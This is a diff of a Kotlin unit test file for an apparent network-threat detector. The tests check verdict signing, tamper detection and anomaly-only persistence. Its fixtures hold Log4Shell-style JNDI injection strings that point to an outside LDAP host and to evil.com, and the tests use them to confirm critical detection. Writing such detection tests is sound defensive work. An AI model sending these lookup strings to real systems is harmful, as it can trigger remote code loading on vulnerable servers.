@@ -15,6 +15,7 @@ import kotlinx.coroutines.flow.MutableStateFlow
 import kotlinx.coroutines.launch
 import kotlinx.coroutines.runBlocking
 import org.junit.Assert.assertEquals
+import org.junit.Assert.assertFalse
 import org.junit.Assert.assertTrue
 import org.junit.Test
 
@@ -61,10 +62,10 @@ class CoreKernelOrchestratorTest {
     }
 
     @Test
-    fun evaluateAndOrchestrate_enrichesIocsEscalatesVaultAndPersistsViaTelemetryStore() = runBlocking {
+    fun evaluateAndOrchestrate_boundsEnrichesAndSignsCompleteVerdict_SAK001() = runBlocking {
         val store = InMemoryTelemetryStore()
         val vault = SakCryptoVault(InMemoryHmacSigner())
-        val detector = HeuristicFlowDetector(vault)
+        val detector = HeuristicFlowDetector()
         val orchestrator = CoreKernelOrchestrator(
             detector = detector,
             cryptoVault = vault,
@@ -73,20 +74,27 @@ class CoreKernelOrchestratorTest {
             repository = store
         )
 
-        val verdict = orchestrator.evaluateAndOrchestrate(
-            FlowTelemetryPayload(
-                flowId = "PURE-JVM-CRIT-1",
-                sourceIp = "172.16.99.104",
-                destinationIp = "10.0.1.25",
-                destinationPort = 8443,
-                payloadBytes = "POST /rpc \${jndi:ldap://198.51.100.42:1389/Exploit}".toByteArray(),
-                timestampEpochMs = 1_760_000_000_000L
-            )
+        val payload = FlowTelemetryPayload(
+            flowId = "PURE-JVM-CRIT-1",
+            sourceIp = "172.16.99.104",
+            destinationIp = "10.0.1.25",
+            destinationPort = 8443,
+            payloadBytes = "POST /rpc \${jndi:ldap://198.51.100.42:1389/Exploit}".toByteArray(),
+            timestampEpochMs = 1_760_000_000_000L
         )
+
+        // Unsigned detector verdict must NOT verify until orchestrated & signed
+        val unsigned = detector.evaluateFlowSync(payload)
+        assertFalse(orchestrator.verifyVerdictSignature(unsigned))
+
+        val verdict = orchestrator.evaluateAndOrchestrate(payload)
 
         assertEquals(ThreatTier.CRITICAL, verdict.threatTier)
         assertTrue(verdict.iocArtifacts.any { it.type == "DESER_GADGET" })
         assertTrue(orchestrator.verifyVerdictSignature(verdict))
+        // SAK-001: stripping IOCs or editing explanation post-orchestration MUST fail verification
+        assertFalse(orchestrator.verifyVerdictSignature(verdict.copy(iocArtifacts = emptyList())))
+        assertFalse(orchestrator.verifyVerdictSignature(verdict.copy(explanation = "FORGED")))
         assertEquals(1, store.verdicts.value.size)
         assertEquals(1, orchestrator.liveAnomalyFeed.value.size)
         assertTrue(vault.state.value.authState != SessionAuthState.NOMINAL)
@@ -96,7 +104,7 @@ class CoreKernelOrchestratorTest {
     fun batchSimulationRunner_runs1KBatchAndCancelsCooperativelyOnPureJvm() = runBlocking {
         val store = InMemoryTelemetryStore()
         val vault = SakCryptoVault(InMemoryHmacSigner())
-        val detector = HeuristicFlowDetector(vault)
+        val detector = HeuristicFlowDetector()
         val orchestrator = CoreKernelOrchestrator(
             detector = detector,
             cryptoVault = vault,
@@ -111,6 +119,7 @@ class CoreKernelOrchestratorTest {
         assertEquals(1_000, result.processedCount)
         assertEquals(1, store.runs.value.size)
         assertEquals(4, store.verdicts.value.size)
+        assertTrue(store.verdicts.value.all { orchestrator.verifyVerdictSignature(it) })
 
         var cancelled = false
         val job = launch {
@@ -127,5 +136,39 @@ class CoreKernelOrchestratorTest {
         job.join()
         assertTrue("Expected cooperative CancellationException", cancelled)
         assertEquals(1, store.runs.value.size)
+    }
+
+    @Test
+    fun evaluateAndOrchestrate_persistOnlyAnomalies_dropsBaselineFromStore() = runBlocking {
+        val store = InMemoryTelemetryStore()
+        val vault = SakCryptoVault(InMemoryHmacSigner())
+        val detector = HeuristicFlowDetector()
+        val orchestrator = CoreKernelOrchestrator(
+            detector = detector,
+            cryptoVault = vault,
+            iocExtractor = IocExtractorEngine(),
+            boundsPolicy = EvidenceBoundsPolicy(),
+            repository = store
+        )
+
+        val baselinePayload = FlowTelemetryPayload(
+            flowId = "BASE-1",
+            sourceIp = "10.0.0.1",
+            destinationIp = "10.0.0.2",
+            destinationPort = 443,
+            payloadBytes = "HEALTHCHECK".toByteArray()
+        )
+        orchestrator.evaluateAndOrchestrate(baselinePayload, persistOnlyAnomalies = true)
+        assertEquals("Baseline flow should not be persisted when persistOnlyAnomalies is true", 0, store.verdicts.value.size)
+
+        val criticalPayload = FlowTelemetryPayload(
+            flowId = "CRIT-1",
+            sourceIp = "10.0.0.1",
+            destinationIp = "10.0.0.2",
+            destinationPort = 443,
+            payloadBytes = "\${jndi:ldap://evil.com/a}".toByteArray()
+        )
+        orchestrator.evaluateAndOrchestrate(criticalPayload, persistOnlyAnomalies = true)
+        assertEquals("Critical flow must be persisted when persistOnlyAnomalies is true", 1, store.verdicts.value.size)
     }
 }
